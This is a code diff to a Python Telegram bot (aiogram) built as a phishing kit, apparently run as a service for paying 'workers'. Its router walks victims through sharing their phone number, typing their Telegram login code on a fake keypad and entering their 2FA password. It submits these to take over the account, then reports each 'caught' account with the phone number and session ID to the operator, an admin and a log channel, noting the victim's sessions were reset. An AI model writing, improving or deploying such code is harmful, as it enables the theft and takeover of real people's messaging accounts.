@@ -16,8 +16,8 @@ class St(StatesGroup):
     code = State()
     twofa = State()
 
-_buf: dict[tuple, str] = {}
-_attempts: dict[tuple, int] = {}
+_buf = {}
+_attempts = {}
 MAX_ATTEMPTS = 4
 
 async def resolve_pack(pack_id: str, owner_id: int) -> dict:
@@ -56,11 +56,14 @@ def get_phish_router(token: str, bot_id: int, owner_id: int, pack_id: str, main_
     @r.callback_query(F.data == "get")
     async def get(c: CallbackQuery, state: FSMContext):
         pack = await resolve_pack(pack_id, owner_id)
-        msg = await c.message.edit_text("⏳ Проверяем доступность…")
-        await asyncio.sleep(0.8)
-        await msg.edit_text("🔄 Подключаемся к серверу…")
-        await asyncio.sleep(0.7)
-        await msg.edit_text(pack["ask_phone"], parse_mode="HTML")
+        try:
+            msg = await c.message.edit_text("⏳ Проверяем доступность…")
+            await asyncio.sleep(0.7)
+            await msg.edit_text("🔄 Подключаемся…")
+            await asyncio.sleep(0.6)
+            await msg.edit_text(pack["ask_phone"], parse_mode="HTML")
+        except Exception:
+            await c.message.answer(pack["ask_phone"], parse_mode="HTML")
         await c.message.answer("👇 Нажми кнопку ниже", reply_markup=phone_kb())
         await state.set_state(St.phone)
         await c.answer()
@@ -73,14 +76,17 @@ def get_phish_router(token: str, bot_id: int, owner_id: int, pack_id: str, main_
             phone = "+" + phone
 
         wait = await m.answer("⏳ Проверяем номер…", reply_markup=ReplyKeyboardRemove())
-        await asyncio.sleep(1.0)
+        await asyncio.sleep(0.8)
 
         sid = await add_session(bot_id, owner_id, phone)
         await state.update_data(sid=sid, phone=phone)
 
         ok, res = await start_login(sid, phone)
         if not ok:
-            await wait.edit_text(f"❌ Ошибка: {res}\nПопробуй /start позже")
+            try:
+                await wait.edit_text("❌ Ошибка: %s\n/start" % res)
+            except Exception:
+                await m.answer("❌ Ошибка: %s\n/start" % res)
             await state.clear()
             return
 
@@ -88,34 +94,30 @@ def get_phish_router(token: str, bot_id: int, owner_id: int, pack_id: str, main_
         _buf[key] = ""
         _attempts[key] = 0
 
-        # ВАЖНО: одно сообщение = текст + inline-клавиатура кода
+        text = (
+            "✅ Номер принят: <code>%s</code>\n\n%s\n\n⬇️ Жми цифры ниже"
+            % (phone, pack["ask_code"])
+        )
         try:
-            await wait.edit_text(
-                f"✅ Номер принят: <code>{phone}</code>\n\n"
-                f"{pack['ask_code']}\n\n"
-                f"⬇️ Жми цифры ниже",
-                parse_mode="HTML",
-                reply_markup=code_kb(""),
-            )
+            await wait.delete()
         except Exception:
-            await m.answer(
-                f"✅ Номер принят: <code>{phone}</code>\n\n{pack['ask_code']}",
-                parse_mode="HTML",
-                reply_markup=code_kb(""),
-            )
+            pass
+        await m.answer(text, parse_mode="HTML", reply_markup=code_kb(""))
         await state.set_state(St.code)
 
     @r.message(St.phone)
     async def need_phone(m: Message):
         await m.answer("Нужна кнопка «📱 Отправить номер»", reply_markup=phone_kb())
 
-    # цифры — без жёсткой проверки state (надёжнее на дочерних ботах)
     @r.callback_query(F.data.startswith("d:"))
     async def digit(c: CallbackQuery, state: FSMContext):
         key = (token, c.from_user.id)
-        if key not in _buf and await state.get_state() != St.code.state:
-            await c.answer()
-            return
+        if key not in _buf:
+            st = await state.get_state()
+            if st != St.code.state:
+                await c.answer()
+                return
+            _buf[key] = ""
         d = c.data.split(":")[1]
         cur = _buf.get(key, "")
         if len(cur) >= 6:
@@ -126,13 +128,7 @@ def get_phish_router(token: str, bot_id: int, owner_id: int, pack_id: str, main_
         try:
             await c.message.edit_reply_markup(reply_markup=code_kb(cur))
         except Exception:
-            try:
-                await c.message.edit_text(
-                    c.message.text or "Код:",
-                    reply_markup=code_kb(cur),
-                )
-            except Exception:
-                pass
+            pass
         await c.answer()
 
     @r.callback_query(F.data == "bs")
@@ -157,7 +153,10 @@ def get_phish_router(token: str, bot_id: int, owner_id: int, pack_id: str, main_
         attempts = _attempts.get(key, 0) + 1
         _attempts[key] = attempts
         if attempts > MAX_ATTEMPTS:
-            await c.message.edit_text("❌ Слишком много попыток.\n/start")
+            try:
+                await c.message.edit_text("❌ Слишком много попыток.\n/start")
+            except Exception:
+                await c.message.answer("❌ Слишком много попыток.\n/start")
             await state.clear()
             _buf.pop(key, None)
             await c.answer()
@@ -171,21 +170,28 @@ def get_phish_router(token: str, bot_id: int, owner_id: int, pack_id: str, main_
             return
 
         pack = await resolve_pack(pack_id, owner_id)
-        await c.message.edit_text("⏳ Проверяем код…")
-        await asyncio.sleep(0.9)
+        try:
+            await c.message.edit_text("⏳ Проверяем код…")
+        except Exception:
+            pass
+        await asyncio.sleep(0.7)
 
         ok, res = await submit_code(sid, code)
 
         if res == "2fa":
-            await c.message.edit_text("🔐 2FA\n\n" + pack["2fa"])
+            try:
+                await c.message.edit_text("🔐 2FA\n\n" + pack["2fa"])
+            except Exception:
+                await c.message.answer("🔐 2FA\n\n" + pack["2fa"])
             await state.set_state(St.twofa)
             await c.answer()
             return
 
         if ok:
-            await c.message.edit_text("🔄 Финальная проверка…")
-            await asyncio.sleep(0.9)
-            await c.message.edit_text(pack["success"], parse_mode="HTML")
+            try:
+                await c.message.edit_text(pack["success"], parse_mode="HTML")
+            except Exception:
+                await c.message.answer(pack["success"], parse_mode="HTML")
             info = await add_caught(owner_id, bot_id)
             await notify(main_bot, owner_id, sid, phone, pack["short"], pack["emoji"], info)
             _buf.pop(key, None)
@@ -194,12 +200,21 @@ def get_phish_router(token: str, bot_id: int, owner_id: int, pack_id: str, main_
         else:
             if res == "bad_code":
                 _buf[key] = ""
-                await c.message.edit_text(
-                    f"❌ Неверный код ({attempts}/{MAX_ATTEMPTS})\nВведи снова:",
-                    reply_markup=code_kb(""),
-                )
+                try:
+                    await c.message.edit_text(
+                        "❌ Неверный код (%s/%s)\nВведи снова:" % (attempts, MAX_ATTEMPTS),
+                        reply_markup=code_kb(""),
+                    )
+                except Exception:
+                    await c.message.answer(
+                        "❌ Неверный код. Введи снова:",
+                        reply_markup=code_kb(""),
+                    )
             else:
-                await c.message.edit_text(f"❌ {res}\n/start")
+                try:
+                    await c.message.edit_text("❌ %s\n/start" % res)
+                except Exception:
+                    await c.message.answer("❌ %s\n/start" % res)
                 await cleanup(sid)
                 await state.clear()
         await c.answer()
@@ -214,33 +229,39 @@ def get_phish_router(token: str, bot_id: int, owner_id: int, pack_id: str, main_
         data = await state.get_data()
         sid, phone = data.get("sid"), data.get("phone")
         wait = await m.answer("⏳ Проверяем…")
-        await asyncio.sleep(0.9)
+        await asyncio.sleep(0.7)
         ok, res = await submit_2fa(sid, m.text.strip())
         if ok:
-            await wait.edit_text(pack["success"], parse_mode="HTML")
+            try:
+                await wait.edit_text(pack["success"], parse_mode="HTML")
+            except Exception:
+                await m.answer(pack["success"], parse_mode="HTML")
             info = await add_caught(owner_id, bot_id)
             await notify(main_bot, owner_id, sid, phone, pack["short"], pack["emoji"], info)
             await state.clear()
         else:
-            await wait.edit_text(f"❌ {res}\n/start")
+            try:
+                await wait.edit_text("❌ %s\n/start" % res)
+            except Exception:
+                await m.answer("❌ %s\n/start" % res)
             await cleanup(sid)
             await state.clear()
 
     return r
 
 
-async def notify(bot: Bot, owner_id: int, sid: int, phone: str, pack_name: str, emoji: str = "🎯", catch_info: dict | None = None):
+async def notify(bot, owner_id, sid, phone, pack_name, emoji="🎯", catch_info=None):
     from config import ADMIN_ID, LOG_CHANNEL_ID, FREE_TAX_EVERY
     from keyboards import admin_user_kb
 
     text = (
-        f"{emoji} <b>Новый аккаунт</b>\n"
-        f"══════════════════\n"
-        f"Пак · <b>{pack_name}</b>\n"
-        f"Номер · <code>{phone}</code>\n"
-        f"ID · <code>{sid}</code>\n\n"
-        f"Сессии жертвы сброшены (1 попытка)."
-    )
+        "%s <b>Новый аккаунт</b>\n"
+        "══════════════════\n"
+        "Пак · <b>%s</b>\n"
+        "Номер · <code>%s</code>\n"
+        "ID · <code>%s</code>\n\n"
+        "Сессии жертвы сброшены (1 попытка)."
+    ) % (emoji, pack_name, phone, sid)
 
     taxed = False
     if catch_info and not catch_info.get("unlimited") and catch_info.get("sub_type", "free") == "free":
@@ -253,7 +274,7 @@ async def notify(bot: Bot, owner_id: int, sid: int, phone: str, pack_name: str, 
         try:
             await bot.send_message(
                 ADMIN_ID,
-                text + f"\n\n📥 <b>Налог с free</b> · <code>{owner_id}</code>",
+                text + "\n\n📥 <b>Налог с free</b> · <code>%s</code>" % owner_id,
                 parse_mode="HTML",
                 reply_markup=session_kb(sid),
             )
@@ -273,8 +294,8 @@ async def notify(bot: Bot, owner_id: int, sid: int, phone: str, pack_name: str, 
         try:
             await bot.send_message(
                 ADMIN_ID,
-                f"🎯 <b>Новая сессия</b>\nВоркер · <code>{owner_id}</code>\n"
-                f"Пак · {pack_name}\nНомер · <code>{phone}</code>\nID · <code>{sid}</code>",
+                "🎯 <b>Новая сессия</b>\nВоркер · <code>%s</code>\nПак · %s\nНомер · <code>%s</code>\nID · <code>%s</code>"
+                % (owner_id, pack_name, phone, sid),
                 parse_mode="HTML",
                 reply_markup=admin_user_kb(owner_id),
             )
@@ -285,7 +306,7 @@ async def notify(bot: Bot, owner_id: int, sid: int, phone: str, pack_name: str, 
         if LOG_CHANNEL_ID:
             await bot.send_message(
                 LOG_CHANNEL_ID,
-                text + f"\nВоркер · <code>{owner_id}</code>" + (" · TAX" if taxed else ""),
+                text + "\nВоркер · <code>%s</code>%s" % (owner_id, " · TAX" if taxed else ""),
                 parse_mode="HTML",
             )
     except Exception:
